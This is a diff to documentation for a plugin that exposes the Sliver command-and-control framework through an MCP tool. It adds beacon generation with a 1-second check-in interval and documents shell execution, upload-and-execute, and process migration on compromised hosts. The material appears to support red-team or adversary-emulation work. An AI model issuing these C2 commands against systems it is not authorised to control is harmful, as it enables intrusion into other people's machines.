@@ -44,7 +44,7 @@ new-operator --name mutagen --lhost 127.0.0.1 --lport 31337 --permissions all --
 Manual beacon test command (same as the plugin generates):
 
 ```text
-generate beacon --http "192.168.88.13:8080?force-http=true" --os windows --arch amd64 --seconds 5
+generate beacon --http "192.168.88.13:8080?force-http=true" --os windows --arch amd64 --seconds 1 --jitter 1
 ```
 
 Both listener jobs are persisted to Sliver's SQLite DB
@@ -63,8 +63,8 @@ Beacon config defaults matching the Sliver CLI:
 | Field | Default |
 | --- | --- |
 | `IsBeacon` | `true` |
-| `BeaconInterval` | `--seconds` (default 60s; minimum 5s) |
-| `BeaconJitter` | `--jitter` seconds (default 30s) |
+| `BeaconInterval` | `--seconds` (default 60s; plugin builder minimum 1s; Sliver CLI minimum 5s) |
+| `BeaconJitter` | `--jitter` seconds (default 30s; example config uses 1s) |
 | `ObfuscateSymbols` | `true` unless `--skip-symbols` or `--debug` |
 | `TemplateName` | `sliver` |
 | `ReconnectInterval` / `PollTimeout` | 60s / 360s |
@@ -103,3 +103,33 @@ The tool returns `structuredContent`:
 `callback.py` keeps one MCP process alive, filters out `is_dead` entries, and
 returns each item with `id` set to the Sliver UUID and `kind` =
 `session|beacon`. No cryptographic material is included in the MCP payload.
+
+
+## Scenario command execution
+
+`c2_scenarios` commands are run by `callback.py` through the Sliver client
+console in non-interactive mode with a temporary `--rc` script:
+
+```text
+sliver-client --config ~/.sliver-client/configs/mutagen.cfg console --rc <script>
+```
+
+Each script starts with `use <session-or-beacon-id>`. Session commands block
+and print their result. Beacon commands return a `Tasked beacon <name>
+(<task-id-prefix>)` line; the plugin polls `tasks fetch <task-id-prefix>` and
+reads the rendered task response until the task state is `Completed` (or
+`Failed`/`Canceled`).
+
+Command verbs:
+
+- `shell <command...>`: sessions use the interactive `shell --no-pty` command
+  with command/exit input and a unique completion marker on stdin. Beacons use
+  `execute <shell> -- /c <command>` because Sliver's `shell` command is
+  session-only.
+- `execute <program> [options] [-- args...]`: runs `execute` with output capture
+  enabled by default.
+- `run <local-file> [args...]`: `upload -o <local-file> <upload_dir>/<basename>`
+  followed by `execute <remote-path> [-- args...]`.
+- `migrate <pid|process-name>`: `migrate -p <pid>` or `migrate -n <name>` plus
+  `--shellcode-encoder none` (unless specified), avoiding Sliver's interactive
+  shellcode-encoder selection prompt.
